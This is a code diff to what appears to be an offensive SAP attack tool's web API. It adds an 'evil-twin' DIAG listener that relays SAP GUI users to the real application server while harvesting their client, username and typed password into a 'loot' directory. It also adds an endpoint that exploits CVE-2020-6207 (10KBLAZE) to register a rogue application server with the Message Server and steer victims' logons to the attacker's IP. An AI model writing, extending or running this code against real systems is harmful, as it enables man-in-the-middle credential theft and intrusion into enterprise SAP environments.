@@ -4781,6 +4781,88 @@ def _ascs_gw_capture_summary(listener) -> dict:
     }
 
 
+# ------------------------------------------------------------------
+# MS logon-load-balancing (evil-twin app server) DIAG capture listener.
+# Mirrors the ASCS_GW registry above, but for the INTERACTIVE logon path:
+# a SAP GUI steered to us (via the CVE-2020-6207 MS fake-app-server register)
+# is relayed to the real app server while we harvest its DIAG logon
+# (client/user/password).  This is the primitive that catches a typed
+# password — which the ASCS_GW/gateway vector structurally cannot see.
+_ms_logon_listeners = {}
+_ms_logon_listeners_lock = threading.Lock()
+
+
+def _ms_logon_listener_get(sid: str):
+    with _ms_logon_listeners_lock:
+        return _ms_logon_listeners.get(sid)
+
+
+def _ms_logon_listener_put(sid: str, listener):
+    with _ms_logon_listeners_lock:
+        _ms_logon_listeners[sid] = listener
+
+
+def _ms_logon_listener_pop(sid: str):
+    with _ms_logon_listeners_lock:
+        return _ms_logon_listeners.pop(sid, None)
+
+
+def _ms_logon_start_capture(sid: str, bind_port: int, upstream=None,
+                            state=None, target_sid: str = "",
+                            bind_host: str = "0.0.0.0"):
+    """Start (or reuse) the DIAG logon-capture listener for *sid*.  Returns
+    ``(listener, started, error)``; never raises (bind failure → error)."""
+    existing = _ms_logon_listener_get(sid)
+    if existing is not None and getattr(existing, "bind_port", None) == bind_port:
+        return existing, False, ""
+    if existing is not None:
+        try:
+            existing.stop()
+        except Exception:
+            pass
+        _ms_logon_listener_pop(sid)
+    try:
+        from sap_ms_logon_capture import DiagLogonCaptureListener
+    except Exception as e:  # pragma: no cover - import guard
+        return None, False, f"import: {type(e).__name__}: {e}"
+    try:
+        lst = DiagLogonCaptureListener(
+            bind_host=bind_host, bind_port=bind_port, upstream=upstream,
+            state=state, target_sid=target_sid, verbose=True).start()
+    except OSError as e:
+        return None, False, f"bind {bind_host}:{bind_port}: {e}"
+    _ms_logon_listener_put(sid, lst)
+    return lst, True, ""
+
+
+def _ms_logon_capture_summary(listener) -> dict:
+    """Non-secret snapshot of a DIAG logon-capture listener: counters +
+    per-logon metadata (user / client / source).  NEVER echoes the captured
+    password — captured credentials surface in the node credential list via
+    track_captured_credential."""
+    if listener is None:
+        return {"listening": False, "bind": "", "captured_logons": 0,
+                "raw_captures": 0, "upstream": "", "logons": [], "captures": []}
+    logons = [{"user": getattr(c, "username", "?"),
+               "client": getattr(c, "client", ""),
+               "kind": getattr(c, "kind", "")}
+              for c in getattr(listener, "captured_credentials", [])]
+    captures = [{"peer": p, "bytes": n, "loot": path}
+                for (p, n, path) in getattr(listener, "raw_captures", [])]
+    up = getattr(listener, "upstream", None)
+    return {
+        "listening":       True,
+        "bind":            f"{listener.bind_host}:{listener.bind_port}",
+        "bind_port":       listener.bind_port,
+        "upstream":        f"{up[0]}:{up[1]}" if up else "",
+        "captured_logons": len(logons),
+        "raw_captures":    len(captures),
+        "loot_dir":        getattr(listener, "loot_dir", ""),
+        "logons":          logons,
+        "captures":        captures,
+    }
+
+
 def create_app(api: SAPMAPApi) -> Bottle:
     app = Bottle()
 
@@ -12047,6 +12129,112 @@ def create_app(api: SAPMAPApi) -> Bottle:
               f"{summ['raw_captures']} raw frame(s)")
         summ["listening"] = False
         return json.dumps(summ)
+
+    # ---- MS logon-load-balancing (evil-twin app server) DIAG capture ----
+    @app.route("/api/node/<sid>/ms_logon_capture_status", method="GET")
+    def node_ms_logon_capture_status(sid):
+        """Non-secret snapshot of the DIAG logon-capture listener: whether
+        it is listening, where it is bound / relaying, and how many logons
+        it has harvested.  The captured passwords are NOT echoed here —
+        they land in the node credential list via track_captured_credential."""
+        response.content_type = "application/json"
+        return json.dumps(_ms_logon_capture_summary(_ms_logon_listener_get(sid)))
+
+    @app.route("/api/node/<sid>/ms_logon_capture_start", method="POST")
+    def node_ms_logon_capture_start(sid):
+        """Arm the DIAG logon-capture listener (evil-twin app server).
+        READ-ONLY w.r.t. the target — it only receives/relays.  In relay
+        mode (default) steered SAP GUIs are proxied to the real app server
+        so the victim gets a working session while we harvest the logon."""
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        bind_port = int(data.get("bind_port") or 3299)
+        relay = data.get("relay", True) is not False
+        up = None
+        if relay:
+            up_host = data.get("upstream_host") or node.ip
+            up_port = int(data.get("upstream_port") or 3200)
+            up = (up_host, up_port)
+        lst, started, err = _ms_logon_start_capture(
+            sid, bind_port, upstream=up, state=api.state, target_sid=sid)
+        if lst is None:
+            print(f"[-] {sid}: DIAG logon capture failed to start: {err}")
+            return json.dumps({"error": err or "listener failed to start"})
+        print(f"[*] {sid}: DIAG logon capture "
+              f"{'started' if started else 'already running'} on "
+              f"0.0.0.0:{lst.bind_port} "
+              f"({'relay->%s:%d' % up if up else 'capture-only'}; "
+              f"loot → {lst.loot_dir})")
+        out = _ms_logon_capture_summary(lst)
+        out["started"] = started
+        return json.dumps(out)
+
+    @app.route("/api/node/<sid>/ms_logon_capture_stop", method="POST")
+    def node_ms_logon_capture_stop(sid):
+        """Stop the DIAG logon-capture listener and report final counts."""
+        response.content_type = "application/json"
+        lst = _ms_logon_listener_pop(sid)
+        if lst is None:
+            return json.dumps({"listening": False,
+                               "error": "no DIAG logon capture running"})
+        summ = _ms_logon_capture_summary(lst)
+        try:
+            lst.stop()
+        except Exception:
+            pass
+        print(f"[*] {sid}: DIAG logon capture stopped — "
+              f"{summ['captured_logons']} logon(s), "
+              f"{summ['raw_captures']} raw frame(s)")
+        summ["listening"] = False
+        return json.dumps(summ)
+
+    @app.route("/api/node/<sid>/ms_logon_steer", method="POST")
+    def node_ms_logon_steer(sid):
+        """GATED MUTATION: steer SAP GUI group-selection logons to our
+        capture listener by registering a rogue DIAG application server with
+        the Message Server (CVE-2020-6207 / 10KBLAZE).  Requires
+        confirm=true AND an armed capture listener (so we know which port to
+        advertise).  Whether it lands depends on an unpatched / un-ACL'd MS
+        and on victim GUIs using MS group selection."""
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        if data.get("confirm") is not True:
+            return json.dumps({"error": "refused: steer is a mutation; "
+                                        "pass confirm=true"})
+        lst = _ms_logon_listener_get(sid)
+        if lst is None:
+            return json.dumps({"error": "arm the capture listener first "
+                                        "(Arm DIAG Logon Capture)"})
+        ms_port = int(data.get("ms_port")
+                      or getattr(node, "cve_2026_58240_ms_port", 0) or 3901)
+        attacker_ip = (data.get("attacker_ip") or "").strip() or \
+            _detect_local_ip(node.ip, getattr(node, "saprouter", "") or "")
+        attacker_port = lst.bind_port
+
+        def _run():
+            from sap_ms_logon_capture import steer_clients_via_ms
+            print(f"[*] {sid}: steering MS {node.ip}:{ms_port} → rogue DIAG "
+                  f"app server {attacker_ip}:{attacker_port}")
+            res = steer_clients_via_ms(node.ip, ms_port, attacker_ip,
+                                       attacker_port=attacker_port,
+                                       confirm=True, target_sid=sid,
+                                       verbose=True)
+            if res.get("steered"):
+                print(f"[!!] {sid}: MS steer sent — SAP GUI group-selection "
+                      f"logons may now be routed to {attacker_ip}:{attacker_port}")
+            else:
+                print(f"[-] {sid}: MS steer did not complete: {res.get('error')}")
+        _bg(f"ms_logon_steer:{sid}", f"{sid}: MS logon steer", _run)
+        return json.dumps({"status": "started",
+                           "attacker": f"{attacker_ip}:{attacker_port}",
+                           "ms_port": ms_port})
+
 
 
     @app.route("/api/node/<sid>/check_linux_lpe", method="POST")
